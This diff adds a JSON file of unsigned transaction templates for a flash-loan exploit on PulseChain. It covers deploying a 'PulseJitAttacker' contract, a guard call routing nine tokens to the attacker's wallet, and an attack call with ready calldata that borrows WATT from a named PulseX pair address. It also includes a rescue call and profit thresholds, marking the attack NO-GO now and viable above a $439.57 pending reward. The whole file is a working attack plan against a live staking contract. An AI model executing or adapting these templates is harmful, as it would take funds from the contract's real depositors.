@@ -1,0 +1,41 @@
+{
+ "chain": "PulseChain",
+ "chain_id": 369,
+ "pinned_block": 28435298,
+ "note": "UNSIGNED templates only. No keys/signatures. Prefer PulseJitExploit.s.sol (deploys PulseJitAttacker, setGuard, attack in one broadcast). Current state is NO-GO (pending $17.31 < break-even $298.16; 90% borrow net -$10.96).",
+ "deployment": {
+  "kind": "contract_creation",
+  "contract": "PulseJitAttacker",
+  "to": null,
+  "value": "0",
+  "note": "forge script deploys PulseJitAttacker with no constructor args"
+ },
+ "set_guard_call": {
+  "to": "<deployed PulseJitAttacker address>",
+  "value": "0",
+  "signature": "setGuard(address[],uint256[],address)",
+  "note": "tokens = [WPLS,PLSX,LOAN,USDL,PXDC,HEXDC,HEX,EARN,FLEX]; minAmounts = preflight minimums; recipient = attacker EOA"
+ },
+ "attack_call": {
+  "to": "<deployed PulseJitAttacker address>",
+  "value": "0",
+  "signature": "attack(uint256)",
+  "args": {
+   "borrowWatt": "227259075374623034205638176"
+  },
+  "note": "90% of live WATT reserve example; optimal borrow is 0 at current pending $17.31 and any positive borrow loses the 0.29% flash fee. For a future pending >= $439.57 optimizer picks ~99.9% reserve; see run.sh.",
+  "calldata_template": "0x64dd891a000000000000000000000000000000000000000000bbfbfb2972fa3237ad8e20"
+ },
+ "flash_repayment": {
+  "provider": "PulseX V2 WATT/WPLS pair 0x956f097E055Fa16Aad35c339E17ACcbF42782DE6",
+  "fee_bps": 29,
+  "formula": "owed = ceil(borrow * 10000 / 9971) WATT repaid to pair inside uniswapV2Call",
+  "principal_returned_by": "Staker.withdraw(stakeId) transfers the same WATT amount staked"
+ },
+ "rescue_call": {
+  "to": "<deployed PulseJitAttacker address>",
+  "value": "0",
+  "signature": "rescue(address,address)",
+  "note": "only recipient (EOA); recover pre-funded fee WATT if attack reverts"
+ }
+}
